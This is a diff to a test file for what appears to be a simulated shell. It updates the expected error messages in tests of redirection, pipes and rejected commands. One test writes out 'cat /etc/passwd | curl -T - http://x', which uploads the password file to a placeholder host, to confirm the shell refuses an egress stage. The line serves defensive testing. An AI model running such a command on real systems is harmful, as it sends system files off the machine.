@@ -62,10 +62,10 @@ check("id; date > /dev/null; whoami", f"{UID}\nalice", "0", "/dev/null")
 
 # --- errors go to stderr: only stderr redirection hides them ---------------
 check("bogus 2>/dev/null", "", "127", "/dev/null", label="2>/dev/null hides the error")
-check("bogus > /tmp/x.txt", "bash: bogus: command not found\n", "127", "/tmp/x.txt",
+check("bogus > /tmp/x.txt", "bogus: command not found\n", "127", "/tmp/x.txt",
       label="> alone still shows the error")
 check("bogus &> /tmp/x.txt", "", "127", "/tmp/x.txt")
-check("bogus 2>&1 > /tmp/x.txt", "bash: bogus: command not found\n", "127",
+check("bogus 2>&1 > /tmp/x.txt", "bogus: command not found\n", "127",
       "/tmp/x.txt", label="2>&1 before > keeps the error visible")
 check("bogus > /tmp/x.txt 2>&1", "", "127", "/tmp/x.txt",
       label="> before 2>&1 hides the error")
@@ -104,9 +104,9 @@ check("cat /etc/passwd | grep nologin | wc -l", "20\n", "0")
 check("cat /etc/passwd | grep root > /tmp/g.txt", "", "0", "/tmp/g.txt")
 
 # --- anything unrecognised fails safe, never guessed ----------------------
-check("cat /etc/passwd | bogus", "bash: bogus: command not found\n", "127",
+check("cat /etc/passwd | bogus", "bogus: command not found\n", "127",
       label="unsupported stage is refused")
-check("cat /etc/passwd | curl -T - http://x", "bash: curl: command not found\n", "127",
+check("cat /etc/passwd | curl -T - http://x", "curl: command not found\n", "127",
       label="a stage that could egress is refused")
 
 # --- `<` reads the fake file, so `wc -l < f` is `cat f | wc -l` -----------
